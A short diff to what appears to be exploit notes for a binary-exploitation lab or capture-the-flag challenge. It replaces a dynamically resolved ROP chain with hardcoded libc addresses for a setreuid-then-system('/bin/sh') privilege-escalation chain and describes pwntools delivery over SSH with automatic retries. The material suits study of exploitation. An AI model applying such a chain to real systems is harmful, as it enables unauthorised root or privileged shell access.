@@ -59,9 +59,9 @@ First 4B non-command (`"AAAA"`) → `puts` → `handle_input` returns → ROP.
 
 **ROP** (`main` has no `setreuid`):
 ```
-[ret] (alignment, ALIGNS=[1,0,2] auto)  ;  setreuid(1032,1032)  ;  pop rdi; &"/bin/sh"  ;  system
+setreuid(1032,1032)  ;  pop rdi; &"/bin/sh"  ;  system      (0 alignment rets here)
 ```
-`setreuid`/`system` via `nm -D`, `/bin/sh` via string search, gadgets via executable-segment search.
+Addresses **hardcoded** (ASLR off): `pop rdi`=`0x7ffff7d0f84b`, `pop rsi`=`0x7ffff7d10b3d`, `setreuid`=`0x7ffff7d27330`, `system`=`0x7ffff7c58750`, `/bin/sh`=`0x7ffff7dcc42f`. Delivery: pwntools + SSH, `recvuntil` on `Trace tag:`/`Resolving`/`Query:`. Alignment is hardcoded 0. If the random canary has a `0x0a`, that run fails → `run_all.sh` retries.
 
 ---
 
